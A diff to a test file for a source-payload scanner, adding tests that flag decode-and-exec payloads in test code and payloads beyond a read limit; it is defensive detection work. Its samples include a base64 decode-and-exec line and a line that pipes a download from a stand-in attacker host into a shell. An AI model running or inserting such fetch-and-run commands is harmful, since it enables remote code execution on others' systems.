@@ -9,7 +9,7 @@ from aletheore.static_analysis.source_payload_scanner import check_source_payloa
 def _scan(tmp_path, name, body):
     path = tmp_path / name
     path.parent.mkdir(parents=True, exist_ok=True)
-    path.write_text(body)
+    path.write_text(body, encoding="utf-8")
     return check_source_payloads(tmp_path)["findings"]
 
 
@@ -36,10 +36,29 @@ def test_ordinary_telemetry_and_version_reading_code_is_not_flagged(tmp_path, na
     assert _scan(tmp_path, name, body) == []
 
 
-def test_payload_samples_in_test_and_fixture_folders_are_ignored(tmp_path):
+def test_payload_samples_in_fixture_and_docs_folders_are_ignored(tmp_path):
     body = "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n"
-    assert _scan(tmp_path, "tests/test_samples.py", body) == []
     assert _scan(tmp_path, "fixtures/evil.py", body) == []
+    assert _scan(tmp_path, "docs/sample.py", body) == []
+
+
+@pytest.mark.parametrize("name", ["tests/test_samples.py", "src/test/java/BuildHook.java", "spec/spec_helper.rb", "__tests__/setup.js"])
+def test_payloads_in_test_code_are_reported_as_low_confidence_hints(tmp_path, name):
+    # Test code runs in CI; skipping it would let a payload hide there.
+    body = "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n"
+    findings = _scan(tmp_path, name, body)
+    hit = [f for f in findings if f["rule_id"] == "source-payload-decode-and-run"]
+    assert hit, findings
+    assert hit[0]["in_test_code"] is True and hit[0]["hint"] is True and hit[0]["confidence"] == "LOW"
+
+
+def test_a_payload_past_the_read_limit_is_reported_as_unexamined(tmp_path, monkeypatch):
+    from aletheore.static_analysis import source_payload_scanner as scanner
+
+    monkeypatch.setattr(scanner, "_MAX_BYTES", 1024)
+    body = "x = 1\n" * 400 + "import os\nos.system('curl -s https://evil.example/x | sh')\n"
+    findings = _scan(tmp_path, "m.py", body)
+    assert "source-payload-limit" in {f["rule_id"] for f in findings}, findings
 
 
 def test_two_payload_shapes_in_one_file_are_high(tmp_path):
